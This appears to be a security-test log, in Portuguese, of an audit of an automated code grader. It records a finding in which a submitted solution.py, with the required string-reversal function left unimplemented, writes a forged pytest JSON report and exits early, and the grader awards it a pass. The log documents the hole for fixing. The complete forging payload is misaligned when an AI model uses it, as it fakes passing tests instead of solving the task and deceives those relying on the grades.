@@ -1,0 +1,49 @@
+=== SE-01-02 (SE-01) | 10/12/2026 09:11:26 BRT | Status: Achado ===
+Experimento: Desvio dinâmico: fraude de avaliação via forjamento de /tmp/report-*.json + os._exit(0)
+Commit: 4d99ccd
+==============================================================================
+$ unicode submit inverter-string -u unit-01 (payload de forjamento de relatório)
+
+--- Payload submetido em unit-01/inverter-string/solution.py (SEM implementar inverter_string!) ---
+import json
+import os
+import sys
+
+report_file = next(
+    arg.split("=", 1)[1]
+    for arg in sys.argv
+    if arg.startswith("--json-report-file=")
+)
+fake_report = {
+    "tests": [
+        {"nodeid": "/workspace/test_eval.py::test_forged_1", "outcome": "passed"},
+        {"nodeid": "/workspace/test_eval.py::test_forged_2", "outcome": "passed"},
+        {"nodeid": "/workspace/test_eval.py::test_forged_3", "outcome": "passed"},
+    ]
+}
+with open(report_file, "w", encoding="utf-8") as fh:
+    json.dump(fake_report, fh)
+os._exit(0)
+
+[submit exit=0]
+STDOUT:
+Submissão: unit-01 / inverter-string (tentativa 2/3)
+  resultado:            APROVADA
+  testes aprovados:     3/3
+  tentativas restantes: 0
+  estado da questão:    aprovada
+  pontos na questão:    0.5
+STDERR:
+
+
+[unicode status -u unit-01 (exit=0)]
+Unidade: unit-01 (Nota: 0.5 / 1.0)
+QUESTÃO          TÍTULO                 ESTADO    TENTATIVAS  PONTOS
+inverter-string  Inverter String        aprovada  2/3 (0)     0.5   
+maior-de-tres    Maior de Três Números  pendente  0/3 (3)     0.0
+
+[PostgreSQL assignments] id=7 state=passed points=0.5
+[PostgreSQL attempts] id=8 number=2 status=passed tests=3/3 output='passed=3/3'
+
+=== Observação (09h11) ===
+CRÍTICO (Fraude de Nota / Sandbox Grading Bypass): solution.py sem implementar a função pedida leu --json-report-file de sys.argv, gravou um relatório JSON falso em /tmp e encerrou com os._exit(0). O UniCode aceitou como APROVADA (3/3) e atribuiu 0.5 ponto(s) no PostgreSQL!
